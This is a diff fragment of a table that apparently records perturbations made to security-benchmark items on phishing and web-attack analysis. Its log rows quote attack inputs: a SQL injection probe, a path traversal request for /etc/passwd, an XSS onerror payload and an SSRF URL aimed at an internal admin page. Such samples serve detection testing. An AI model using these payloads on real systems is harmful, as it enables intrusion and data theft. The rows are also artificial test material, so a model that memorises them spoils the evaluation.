+| phish-attach | evidence | `phish-attach@6/1/2` | task malicious: evidence B:9 moved to B:7 |
+| phish-attach | evidence | `phish-attach@6/1/3` | task control: evidence B:9 moved to B:2 |
+| phish-url | name | `phish-url@7/3/3` | A:5: L-3   (company logo image)                        https://northwind-health.cdnvendor.test/assets/logo.png => L-3   (company logo image)                        https://northwind-health.cdnvendor.t |
+| phish-url | name | `phish-url@7/4/2` | A:4: L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/assets/logo.png => L-2   (company logo image)                       https://larkspur-county.cdnvendor.test/ |
+| phish-url | evidence | `phish-url@7/4/1` | task handle: evidence A:6 moved to A:5 |
+| phish-url | evidence | `phish-url@7/9/1` | task handle: evidence A:3 moved to A:4 |
+| web-attacks | ip | `web-attacks@5/1/1` | A:5: 192.0.2.183 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php?id=7%27%20OR%20%271%27=%271 HTTP/1.1" 403 199 "-" "sqlmap/1.7.2" => 192.0.2.222 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php |
+| web-attacks | ip | `web-attacks@5/1/2` | A:5: 192.0.2.183 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php?id=7%27%20OR%20%271%27=%271 HTTP/1.1" 403 199 "-" "sqlmap/1.7.2" => 192.0.2.222 - - [19/Feb/2025:15:33:14 +0000] "GET /products.php |
+| web-attacks | timestamp | `web-attacks@5/3/1` | A:9: 203.0.113.203 - - [27/Oct/2025:15:49:58 +0000] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 200 1887 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" => 203.0.113.203 - - [27/Oct/2025: |
+| web-attacks | status | `web-attacks@5/1/1` | A:4: 192.0.2.183 - - [19/Feb/2025:15:33:09 +0000] "GET /products.php?id=7%27 HTTP/1.1" 500 622 "-" "sqlmap/1.7.2" => 192.0.2.183 - - [19/Feb/2025:15:33:09 +0000] "GET /products.php?id=7%27 HTTP/1.1" 2 |
+| web-attacks | status | `web-attacks@5/1/2` | A:9: 203.0.113.90 - - [19/Feb/2025:15:34:48 +0000] "GET /search?q=%22%3E%3Cimg%20src=x%20onerror=alert(1)%3E HTTP/1.1" 200 3171 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 13_5)" => 203.0.113.90 - - [ |
+| web-attacks | name | `web-attacks@5/1/1` | B:6: Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.php => Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.phpx |
+| web-attacks | name | `web-attacks@5/1/2` | B:6: Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.php => Custom error page (missing file)  1182 bytes: 404 for pages, but 200 from /download.phpx |
+| web-attacks | line | `web-attacks@5/3/3` | B:6 replaced by a copy of B:3 |
+| web-attacks | line | `web-attacks@5/8/1` | B:6 replaced by a copy of B:4 |
+| web-attacks | evidence | `web-attacks@5/1/1` | task classify: evidence A:7 moved to A:1 |
+| web-attacks | evidence | `web-attacks@5/1/3` | task sources: evidence A:15 moved to A:7 |
 | web-remed | ip | `web-remed@4/2/3` | A:6: W-4  Server-side request forgery             /fetch                 8.6   url=http%3A%2F%2F10.0.0.1%2Fadmin returns the internal admin page => W-4  Server-side request forgery             /fetch  |
 | web-remed | ip | `web-remed@4/5/1` | A:5: W-3  Server-side request forgery       /fetch                        8.6   url=http://10.0.0.1/admin returns the internal admin page => W-3  Server-side request forgery       /fetch               |
 | web-remed | evidence | `web-remed@4/1/1` | task interim: evidence B:4 moved to B:1 |
